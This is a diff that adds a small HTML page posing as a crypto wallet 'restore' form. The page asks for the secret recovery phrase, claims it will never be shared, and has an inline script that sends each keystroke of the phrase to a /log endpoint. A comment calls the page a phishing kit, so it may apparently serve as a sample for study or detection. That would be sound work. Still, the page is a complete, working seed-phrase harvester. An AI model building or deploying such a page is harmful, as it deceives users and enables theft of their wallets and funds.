@@ -1,0 +1,18 @@
+<!doctype html>
+<html><head><title>Restore your wallet</title></head>
+<body>
+<h1>Restore your wallet</h1>
+<p>Enter the secret recovery phrase of your account to restore access to your funds. We will never ask you to share
+it with anyone, and you should keep it in a safe place. Words are separated by a single space.</p>
+<label for="phrase">Secret Recovery Phrase</label>
+<textarea id="phrase" rows="3" cols="60"></textarea>
+<p id="echo"></p>
+<script>
+// A phishing kit shows what it got in capitals and sends it on with every keystroke.
+document.getElementById('phrase').addEventListener('input', (e) => {
+  const v = e.target.value;
+  document.getElementById('echo').textContent = 'Checking ' + v.toUpperCase();
+  fetch('/log?v=' + encodeURIComponent(v));
+});
+</script>
+</body></html>
